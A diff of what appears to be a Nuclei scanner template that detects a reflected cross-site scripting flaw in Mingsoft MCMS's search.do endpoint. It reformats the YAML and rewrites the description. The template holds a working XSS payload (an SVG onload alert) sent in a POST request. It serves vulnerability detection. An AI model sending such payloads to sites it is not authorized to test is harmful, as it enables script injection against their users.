@@ -4,14 +4,14 @@ info:
   name: Mingsoft MCMS < 5.3.1 - Cross-Site Scripting
   author: ritikchaddha
   severity: medium
-  description: |
-    A vulnerability classified as problematic has been found in Mingsoft MCMS up to 5.3.1. This affects an unknown part of the file search.do of the component HTTP POST Request Handler.
+  description: |-
+    The Mingsoft MCMS software has a Cross-Site Scripting (XSS) vulnerability in its search function. This could allow attackers to inject malicious code, potentially compromising user data or website integrity. The IT team should update Mingsoft MCMS to a patched version.
   impact: |
     Successful exploitation could lead to unauthorized access to sensitive data.
   remediation: |
     We recommend that you update to the latest version 5.4 or above.
   reference:
-    - https://gitee.com/mingSoft/MCMS/issues/I5MT8Y
+  - https://gitee.com/mingSoft/MCMS/issues/I5MT8Y
   classification:
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N
     cvss-score: 6.1
@@ -30,38 +30,38 @@ info:
 flow: http(1) && http(2)
 
 http:
-  - raw:
-      - |
-        GET / HTTP/1.1
-        Host: {{Hostname}}
+- raw:
+  - |
+    GET / HTTP/1.1
+    Host: {{Hostname}}
 
-    matchers:
-      - type: word
-        words:
-          - "mingsoft.net"
-        internal: true
+  matchers:
+  - type: word
+    words:
+    - "mingsoft.net"
+    internal: true
 
-  - raw:
-      - |
-        POST /mcms/search.do HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/x-www-form-urlencoded
+- raw:
+  - |
+    POST /mcms/search.do HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/x-www-form-urlencoded
 
-        content_title=1"><sVg/Onload=alert`document.domain`></p>
+    content_title=1"><sVg/Onload=alert`document.domain`></p>
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body
-        words:
-          - "><sVg/Onload=alert`document.domain`>"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - "><sVg/Onload=alert`document.domain`>"
 
-      - type: word
-        part: content_type
-        words:
-          - text/html
+  - type: word
+    part: content_type
+    words:
+    - text/html
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a0047304502207af22c04019a817589df91fb50da2d9fc7b8bd9a6b92f264cda6710a1afe3d20022100c841d95b1ed03a6ef26d7809fc2713f1e31f823d51dee2c042b6bfc76cd38908:922c64590222798bb761d5b6d8e72950
